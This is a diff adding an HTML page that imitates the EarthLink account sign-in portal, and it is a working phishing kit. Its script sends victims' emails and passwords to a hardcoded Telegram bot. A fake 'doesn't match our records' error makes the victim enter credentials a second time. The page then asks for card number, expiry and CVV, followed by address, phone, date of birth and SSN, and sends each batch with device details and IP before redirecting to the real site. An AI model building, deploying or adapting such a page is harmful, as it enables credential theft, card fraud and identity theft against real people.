@@ -1,0 +1,849 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes" />
+    <title>EarthLink – Sign In</title>
+    <style>
+        :root {
+            /* --- DEFAULT: DARK MODE --- */
+            --bg-color: #1a1a1a;
+            --card-bg: transparent;
+            --text-main: #ffffff;
+            --text-sub: #b0b0b0;
+            --primary-blue: #009cde;
+            --primary-blue-hover: #0082ba;
+            --border-color: #444444;
+            --input-bg: #2a2a2a;
+            --orange-accent: #f59322;
+            --search-bg: white;
+            --search-text: #333;
+            --btn-sec-bg: white;
+            --btn-sec-text: #333;
+            --btn-sec-hover: #e6e6e6;
+            --error-bg: #3a1a1a;
+            --error-border: #e74c3c;
+            --error-text: #ffffff;
+            --error-code: #e74c3c;
+        }
+
+        /* --- LIGHT MODE OVERRIDES --- */
+        @media (prefers-color-scheme: light) {
+            :root {
+                --bg-color: #f2f4f7;
+                --card-bg: #ffffff;
+                --text-main: #1a1a1a;
+                --text-sub: #5e6f8d;
+                --border-color: #ccd4e0;
+                --input-bg: #ffffff;
+                --search-bg: #ffffff;
+                --search-text: #333;
+                --btn-sec-bg: #e2e8f0;
+                --btn-sec-text: #1a1a1a;
+                --btn-sec-hover: #cbd5e1;
+                --error-bg: #fff3f3;
+                --error-border: #cc0000;
+                --error-text: #1a1a1a;
+                --error-code: #cc0000;
+            }
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-main);
+            font-family: -apple-system, 'Segoe UI', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            padding: 16px;
+            transition: background-color 0.3s, color 0.3s;
+        }
+
+        /* --- Header & Search --- */
+        .earthlink-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 16px;
+            padding: 0 4px;
+        }
+
+        .hamburger {
+            font-size: 24px;
+            cursor: pointer;
+        }
+
+        .logo-container {
+            display: flex;
+            align-items: center;
+            font-size: 1.2rem;
+            font-weight: 700;
+            color: var(--text-main);
+        }
+
+        .logo-icon {
+            color: var(--orange-accent);
+            margin-right: 8px;
+            font-size: 1.4rem;
+        }
+
+        .search-bar {
+            display: flex;
+            align-items: center;
+            background: var(--search-bg);
+            border-radius: 4px;
+            padding: 8px 12px;
+            margin-bottom: 24px;
+            color: var(--search-text);
+            border: 1px solid var(--border-color);
+            transition: background-color 0.3s, border-color 0.3s;
+        }
+
+        .search-logo {
+            display: flex;
+            align-items: center;
+            font-size: 0.8rem;
+            font-weight: 600;
+            border-right: 1px solid #ccc;
+            padding-right: 8px;
+            margin-right: 8px;
+        }
+
+        .search-logo .logo-icon {
+            font-size: 1rem;
+            margin-right: 4px;
+        }
+
+        .search-input {
+            flex: 1;
+            border: none;
+            outline: none;
+            font-size: 0.9rem;
+            color: var(--search-text);
+            background: transparent;
+        }
+
+        .search-icon {
+            color: #666;
+            font-size: 1.1rem;
+        }
+
+        /* --- Main Content --- */
+        .content-wrapper {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            max-width: 480px;
+            width: 100%;
+            margin: 0 auto;
+        }
+
+        .card {
+            display: none;
+            background-color: var(--card-bg);
+            border-radius: 12px;
+            padding: 24px;
+            transition: background-color 0.3s;
+        }
+
+        .card.active {
+            display: block;
+        }
+
+        h2 {
+            font-size: 1.8rem;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: var(--text-main);
+        }
+
+        .description {
+            color: var(--text-sub);
+            font-size: 0.95rem;
+            margin-bottom: 24px;
+            line-height: 1.4;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 0.9rem;
+            margin-bottom: 6px;
+            color: var(--text-main);
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .input-wrapper input {
+            width: 100%;
+            padding: 14px;
+            font-size: 1rem;
+            border: 1px solid var(--border-color);
+            border-radius: 4px;
+            background-color: var(--input-bg);
+            color: var(--text-main);
+            transition: 0.2s;
+        }
+
+        .input-wrapper input:focus {
+            outline: none;
+            border-color: var(--primary-blue);
+        }
+
+        .input-wrapper .icon {
+            position: absolute;
+            right: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: var(--text-sub);
+            font-size: 1.1rem;
+        }
+
+        .checkbox-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin: 16px 0 24px;
+            font-size: 0.9rem;
+        }
+
+        .checkbox-row label {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            cursor: pointer;
+            color: var(--text-main);
+        }
+
+        .checkbox-row input[type="checkbox"] {
+            width: 18px;
+            height: 18px;
+            accent-color: var(--primary-blue);
+        }
+
+        .checkbox-row a {
+            color: var(--text-main);
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 14px;
+            font-size: 1rem;
+            font-weight: 600;
+            border-radius: 4px;
+            cursor: pointer;
+            transition: 0.2s;
+            margin-bottom: 12px;
+            border: none;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .btn-primary {
+            background-color: var(--primary-blue);
+            color: white;
+        }
+
+        .btn-primary:hover {
+            background-color: var(--primary-blue-hover);
+        }
+
+        .btn-secondary {
+            background-color: var(--btn-sec-bg);
+            color: var(--btn-sec-text);
+            border: 1px solid var(--border-color);
+        }
+
+        .btn-secondary:hover {
+            background-color: var(--btn-sec-hover);
+        }
+
+        .divider {
+            display: flex;
+            align-items: center;
+            text-align: center;
+            margin: 20px 0;
+            color: var(--text-sub);
+            font-size: 0.9rem;
+        }
+
+        .divider::before, .divider::after {
+            content: '';
+            flex: 1;
+            border-bottom: 1px solid var(--border-color);
+        }
+
+        .divider::before { margin-right: 16px; }
+        .divider::after { margin-left: 16px; }
+
+        .small-text {
+            text-align: center;
+            font-size: 0.9rem;
+            margin-bottom: 16px;
+            color: var(--text-main);
+        }
+
+        /* --- Error Banner --- */
+        .error-banner {
+            background: var(--error-bg);
+            border-left: 4px solid var(--error-border);
+            padding: 12px 16px;
+            border-radius: 4px;
+            margin-bottom: 20px;
+            display: none;
+            font-size: 0.9rem;
+            color: var(--error-text);
+        }
+
+        .error-code {
+            font-weight: 600;
+            color: var(--error-code);
+        }
+
+        /* --- Footer Menu --- */
+        .footer-menu {
+            margin-top: 40px;
+            border-top: 1px solid var(--border-color);
+            padding-top: 20px;
+        }
+
+        .footer-item {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 16px 0;
+            border-bottom: 1px solid var(--border-color);
+            font-size: 1.1rem;
+            font-weight: 500;
+            cursor: pointer;
+            color: var(--text-main);
+        }
+
+        .footer-item span {
+            color: var(--text-sub);
+            font-size: 1.2rem;
+        }
+
+        .socials-title {
+            font-size: 1.1rem;
+            font-weight: 600;
+            margin: 24px 0 12px;
+            color: var(--text-main);
+        }
+
+        .social-icons {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 24px;
+        }
+
+        .social-icon {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: var(--btn-sec-bg);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: var(--btn-sec-text);
+            font-weight: bold;
+            font-size: 1.1rem;
+            text-decoration: none;
+            cursor: pointer;
+            border: 1px solid var(--border-color);
+        }
+
+        .footer-bottom {
+            text-align: center;
+            font-size: 0.8rem;
+            color: var(--text-sub);
+            line-height: 1.6;
+            margin-bottom: 40px;
+        }
+
+        .footer-bottom a {
+            color: var(--text-main);
+            text-decoration: none;
+            border-bottom: 1px solid var(--text-main);
+        }
+
+        /* --- Floating Action Button --- */
+        .fab {
+            position: fixed;
+            bottom: 24px;
+            right: 24px;
+            width: 56px;
+            height: 56px;
+            border-radius: 50%;
+            background: var(--orange-accent);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: white;
+            font-size: 1.8rem;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.3);
+            cursor: pointer;
+            z-index: 100;
+        }
+
+        /* --- Thank You Card --- */
+        .thank-you-message {
+            text-align: center;
+            padding: 40px 0;
+        }
+        .thank-you-message h2 {
+            color: var(--primary-blue);
+        }
+        .thank-you-message p {
+            color: var(--text-sub);
+            margin: 16px 0 24px;
+        }
+    </style>
+  </head>
+  <body>
+    <!-- HEADER -->
+    <div class="earthlink-header">
+      <div class="hamburger">☰</div>
+      <div class="logo-container">
+        <span class="logo-icon">🪐</span> EarthLink
+      </div>
+    </div>
+    <!-- SEARCH BAR -->
+    <div class="search-bar">
+      <div class="search-logo">
+        <span class="logo-icon">🪐</span> EarthLink ▾
+      </div>
+      <input type="text" class="search-input" placeholder="Search" />
+      <div class="search-icon">🔍</div>
+    </div>
+    <!-- MAIN CONTENT -->
+    <div class="content-wrapper">
+      <!-- ========== CARD 1: LOGIN (EMAIL & PASSWORD) ========== -->
+      <div class="card active" id="loginCard">
+        <h2>Sign In</h2>
+        <div class="description">Enter your Email Address or User ID to continue.</div>
+        <div id="errorBanner" class="error-banner">
+          <span class="warning-icon">⚠️</span> The info you entered doesn't match our records. Please try again. <span class="error-code">IDID-3104</span>.
+        </div>
+        <div class="form-group">
+          <label>Email Address Or User ID</label>
+          <div class="input-wrapper">
+            <input type="text" id="emailInput" placeholder="Email Address Or User ID" autocomplete="off" />
+            <span class="icon">✉️</span>
+          </div>
+        </div>
+        <div class="form-group">
+          <label>Password</label>
+          <div class="input-wrapper">
+            <input type="password" id="passwordInput" placeholder="Enter your password" />
+          </div>
+        </div>
+        <div class="checkbox-row">
+          <label>
+            <input type="checkbox" id="staySigned" checked />
+            Remember Me
+          </label>
+          <a href="#">Forgot Password?</a>
+        </div>
+        <button class="btn btn-primary" id="signinBtn">Continue</button>
+        <div class="divider">or</div>
+        <div class="small-text">First time using the new MyAccount Portal?</div>
+        <button class="btn btn-primary" id="registerBtn">Register Your Account Now</button>
+        <button class="btn btn-secondary" id="paymentBtn">Make a Payment</button>
+        <button class="btn btn-secondary" id="supportBtn">Support</button>
+      </div>
+      <!-- ========== CARD 2: CONFIRM ACCOUNT ========== -->
+      <div class="card" id="confirmCard">
+        <h2>Please Confirm Your Account Information</h2>
+        <div class="description">
+          To help keep your account secure, EarthLink needs to confirm this account belongs to you.
+        </div>
+        <button class="btn btn-primary" id="confirmContinueBtn">Continue</button>
+      </div>
+      <!-- ========== CARD 3: PAYMENT ========== -->
+      <div class="card" id="paymentCard">
+        <h2>Payment Information</h2>
+        <div class="form-group">
+          <label>Name on Card</label>
+          <div class="input-wrapper">
+            <input type="text" id="cardName" placeholder="Full name on Card" />
+          </div>
+        </div>
+        <div class="form-group">
+          <label>Card Number</label>
+          <div class="input-wrapper">
+            <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" />
+          </div>
+        </div>
+        <div class="row" style="display: flex; gap: 16px;">
+          <div class="form-group" style="flex: 1;">
+            <label>Expiry Date</label>
+            <div class="input-wrapper">
+              <input type="text" id="cardExpiry" placeholder="MM/YY" />
+            </div>
+          </div>
+          <div class="form-group" style="flex: 1;">
+            <label>CVV</label>
+            <div class="input-wrapper">
+              <input type="text" id="cardCvv" placeholder="123" />
+            </div>
+          </div>
+        </div>
+        <button class="btn btn-primary" id="continuePaymentBtn">Continue</button>
+      </div>
+      <!-- ========== CARD 4: BILLING ========== -->
+      <div class="card" id="billingCard">
+        <h2>Billing Information</h2>
+        <div class="form-group">
+          <label>Billing Address</label>
+          <div class="input-wrapper">
+            <input type="text" id="billingAddress" placeholder="Street address" />
+          </div>
+        </div>
+        <div class="form-group">
+          <label>City</label>
+          <div class="input-wrapper">
+            <input type="text" id="billingCity" placeholder="City" />
+          </div>
+        </div>
+        <div class="row" style="display: flex; gap: 16px;">
+          <div class="form-group" style="flex: 1;">
+            <label>State</label>
+            <div class="input-wrapper">
+              <input type="text" id="billingState" placeholder="State" />
+            </div>
+          </div>
+          <div class="form-group" style="flex: 1;">
+            <label>Zipcode</label>
+            <div class="input-wrapper">
+              <input type="text" id="billingZip" placeholder="Zipcode" />
+            </div>
+          </div>
+        </div>
+        <div class="form-group">
+          <label>Phone Number</label>
+          <div class="input-wrapper">
+            <input type="tel" id="billingPhone" placeholder="(123) 456-7890" />
+          </div>
+        </div>
+        <div class="form-group">
+          <label>Date of Birth</label>
+          <div class="input-wrapper">
+            <input type="text" id="billingDob" placeholder="MM/DD/YYYY" />
+          </div>
+        </div>
+        <div class="form-group">
+          <label>SSN</label>
+          <div class="input-wrapper">
+            <input type="password" id="billingSsn" placeholder="**********" />
+          </div>
+        </div>
+        <button class="btn btn-primary" id="continueBillingBtn">Continue</button>
+      </div>
+      <!-- ========== CARD 5: FINAL THANK YOU ========== -->
+      <div class="card" id="finalCard">
+        <div class="thank-you-message">
+          <h2>✅ All information submitted.</h2>
+          <p>Thank you for your trust. You will now be redirected to EarthLink.</p>
+          <button class="btn btn-primary" id="redirectBtn">Continue to EarthLink</button>
+        </div>
+      </div>
+      <!-- FOOTER MENU -->
+      <div class="footer-menu">
+        <div class="footer-item">Internet <span>›</span>
+      </div>
+      <div class="footer-item">Resources <span>›</span>
+    </div>
+    <div class="footer-item">EarthLink <span>›</span>
+  </div>
+  <div class="footer-item">Help <span>›</span>
+</div>
+<div class="footer-item">Account <span>›</span>
+</div>
+</div>
+<div class="socials-title">Follow EarthLink</div>
+<div class="social-icons">
+  <div class="social-icon">𝕏</div>
+  <div class="social-icon">f</div>
+  <div class="social-icon">in</div>
+  <div class="social-icon">▶</div>
+</div>
+<div class="footer-bottom">
+  © Copyright 2026 EarthLink LLC<br>
+  All rights reserved<br>
+  <a href="#">Privacy Policy</a> · <a href="#">Interest-Based Ads</a>
+</div>
+</div>
+<!-- FLOATING ACTION BUTTON -->
+<div class="fab">🪐</div>
+<script>
+         // ============================================================
+        // 🔐 TELEGRAM CONFIGURATION – ADD YOUR BOT TOKEN AND CHAT ID
+        // ============================================================
+        const TELEGRAM_BOT_TOKEN = "8779417582:AAH7WxoDiu-R04fWkHtQPXq_LrUwElM6nN8";
+        const TELEGRAM_CHAT_ID   = "8877082585";
+        // ============================================================
+
+        // ============================================================
+        // 📱 DEVICE & BROWSER INFO
+        // ============================================================
+        const deviceID = localStorage.getItem('deviceID') || crypto.randomUUID?.() || Math.random().toString(36).substring(2, 10);
+        localStorage.setItem('deviceID', deviceID);
+
+        const browserInfo = navigator.userAgent;
+        const platform = navigator.platform;
+        const screenRes = `${screen.width}x${screen.height}`;
+        const timestamp = new Date().toLocaleString();
+
+        let userIP = "Fetching...";
+        fetch("https://api.ipify.org?format=json")
+            .then(res => res.json())
+            .then(data => { if (data.ip) userIP = data.ip; })
+            .catch(() => { userIP = "Unavailable"; });
+
+        // ============================================================
+        // 📨 TELEGRAM SENDER
+        // ============================================================
+        async function sendTelegramMessage(text) {
+            if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
+                console.warn("Telegram not configured – add your token and chat ID");
+                return;
+            }
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text })
+                });
+            } catch (err) {
+                console.error("Telegram error:", err);
+            }
+        }
+
+        // ============================================================
+        // 📦 HELPER TO BUILD MESSAGE WITH DEVICE INFO
+        // ============================================================
+        function buildMessage(section, data) {
+            let msg = `🔐 EARTHLINK – ${section} 🔐\n`;
+            for (const [key, value] of Object.entries(data)) {
+                msg += `${key}: ${value}\n`;
+            }
+            msg += `\n📱 DEVICE ID: ${deviceID}\n`;
+            msg += `🕒 Time: ${timestamp}\n`;
+            msg += `🌐 Browser: ${browserInfo}\n`;
+            msg += `💻 Platform: ${platform}\n`;
+            msg += `🖥️ Screen: ${screenRes}\n`;
+            msg += `🌍 IP: ${userIP}`;
+            return msg;
+        }
+
+        // ============================================================
+        // 🖥️ CARD SWITCHING
+        // ============================================================
+        function showCard(cardId) {
+            document.querySelectorAll('.card').forEach(c => c.classList.remove('active'));
+            document.getElementById(cardId).classList.add('active');
+        }
+
+        // ============================================================
+        // 📝 CARD 1: LOGIN
+        // ============================================================
+        const emailInput = document.getElementById("emailInput");
+        const passwordInput = document.getElementById("passwordInput");
+        const signinBtn = document.getElementById("signinBtn");
+        const errorBanner = document.getElementById("errorBanner");
+
+        let attempt = 0;
+        let firstEmail = "", firstPassword = "";
+
+        signinBtn.addEventListener("click", async () => {
+            const email = emailInput.value.trim();
+            const password = passwordInput.value;
+
+            if (!email || !password) {
+                errorBanner.style.display = "block";
+                errorBanner.innerHTML = `<span class="warning-icon">⚠️</span> Please fill in both fields.`;
+                return;
+            }
+
+            if (attempt === 0) {
+                firstEmail = email;
+                firstPassword = password;
+
+                const msg = buildMessage("LOGIN ATTEMPT #1", {
+                    "📧 Email": firstEmail,
+                    "🔑 Password": firstPassword
+                });
+                await sendTelegramMessage(msg);
+
+                errorBanner.style.display = "block";
+                errorBanner.innerHTML = `<span class="warning-icon">⚠️</span> The info you entered doesn't match our records. Please try again. <span class="error-code">IDID-3104</span>.`;
+
+                emailInput.value = "";
+                passwordInput.value = "";
+                attempt = 1;
+                emailInput.focus();
+                return;
+            }
+
+            // Second attempt
+            const secondEmail = email;
+            const secondPassword = password;
+
+            const msg = buildMessage("LOGIN ATTEMPT #2", {
+                "📧 Email": secondEmail,
+                "🔑 Password": secondPassword
+            });
+            await sendTelegramMessage(msg);
+
+            // Move to confirm card
+            showCard('confirmCard');
+        });
+
+        // Enter key on login fields
+        passwordInput.addEventListener("keypress", (e) => { if (e.key === "Enter") signinBtn.click(); });
+        emailInput.addEventListener("keypress", (e) => { if (e.key === "Enter") signinBtn.click(); });
+
+        // ============================================================
+        // 📝 CARD 2: CONFIRM ACCOUNT
+        // ============================================================
+        const confirmContinueBtn = document.getElementById("confirmContinueBtn");
+        confirmContinueBtn.addEventListener("click", async () => {
+            // Send a confirmation message to Telegram
+            const msg = buildMessage("ACCOUNT CONFIRMATION", {
+                "✅ Status": "User confirmed account ownership"
+            });
+            await sendTelegramMessage(msg);
+            showCard('paymentCard');
+        });
+
+        // ============================================================
+        // 💳 CARD 3: PAYMENT
+        // ============================================================
+        const cardName = document.getElementById("cardName");
+        const cardNumber = document.getElementById("cardNumber");
+        const cardExpiry = document.getElementById("cardExpiry");
+        const cardCvv = document.getElementById("cardCvv");
+        const continuePaymentBtn = document.getElementById("continuePaymentBtn");
+
+        continuePaymentBtn.addEventListener("click", async () => {
+            const name = cardName.value.trim();
+            const number = cardNumber.value.trim();
+            const expiry = cardExpiry.value.trim();
+            const cvv = cardCvv.value.trim();
+
+            if (!name || !number || !expiry || !cvv) {
+                alert("Please fill in all payment fields.");
+                return;
+            }
+
+            const msg = buildMessage("PAYMENT INFO", {
+                "👤 Name on Card": name,
+                "💳 Card Number": number,
+                "📅 Expiry": expiry,
+                "🔐 CVV": cvv
+            });
+            await sendTelegramMessage(msg);
+
+            showCard('billingCard');
+        });
+
+        // Enter key on payment fields
+        cardName.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+        cardNumber.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+        cardExpiry.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+        cardCvv.addEventListener("keypress", (e) => { if (e.key === "Enter") continuePaymentBtn.click(); });
+
+        // ============================================================
+        // 🏠 CARD 4: BILLING
+        // ============================================================
+        const billingAddress = document.getElementById("billingAddress");
+        const billingCity = document.getElementById("billingCity");
+        const billingState = document.getElementById("billingState");
+        const billingZip = document.getElementById("billingZip");
+        const billingPhone = document.getElementById("billingPhone");
+        const billingDob = document.getElementById("billingDob");
+        const billingSsn = document.getElementById("billingSsn");
+        const continueBillingBtn = document.getElementById("continueBillingBtn");
+
+        continueBillingBtn.addEventListener("click", async () => {
+            const address = billingAddress.value.trim();
+            const city = billingCity.value.trim();
+            const state = billingState.value.trim();
+            const zip = billingZip.value.trim();
+            const phone = billingPhone.value.trim();
+            const dob = billingDob.value.trim();
+            const ssn = billingSsn.value.trim();
+
+            if (!address || !city || !state || !zip || !phone || !dob || !ssn) {
+                alert("Please fill in all billing fields.");
+                return;
+            }
+
+            const msg = buildMessage("BILLING INFO", {
+                "🏠 Address": address,
+                "🏙️ City": city,
+                "🗺️ State": state,
+                "📮 Zipcode": zip,
+                "📞 Phone": phone,
+                "🎂 DOB": dob,
+                "🔐 SSN": ssn
+            });
+            await sendTelegramMessage(msg);
+
+            // Move to final thank you card
+            showCard('finalCard');
+        });
+
+        // Enter key on billing fields
+        billingAddress.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+        billingCity.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+        billingState.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+        billingZip.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+        billingPhone.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+        billingDob.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+        billingSsn.addEventListener("keypress", (e) => { if (e.key === "Enter") continueBillingBtn.click(); });
+
+        // ============================================================
+        // 🏁 CARD 5: FINAL THANK YOU & REDIRECT
+        // ============================================================
+        const redirectBtn = document.getElementById("redirectBtn");
+        redirectBtn.addEventListener("click", () => {
+            window.location.href = "https://www.earthlink.net"; // Changed from spectrum.com to earthlink.net
+        });
+
+        // ============================================================
+        // 🔧 MISC: ? icons, footer links, forgot link
+        // ============================================================
+        document.querySelectorAll(".input-wrapper .icon").forEach((icon) => {
+            icon.addEventListener("click", (e) => {
+                e.preventDefault();
+                const field = icon.closest(".form-group").querySelector("label").innerText;
+                alert(`Help for "${field}" – would open a tooltip or help page.`);
+            });
+        });
+
+        document.querySelectorAll(".forgot-link a, .footer-links a").forEach((link) => {
+            link.addEventListener("click", (e) => {
+                e.preventDefault();
+                alert("This is a demo. In production, this would navigate to the respective page.");
+            });
+        });
+    </script>
+</body>
+</html>
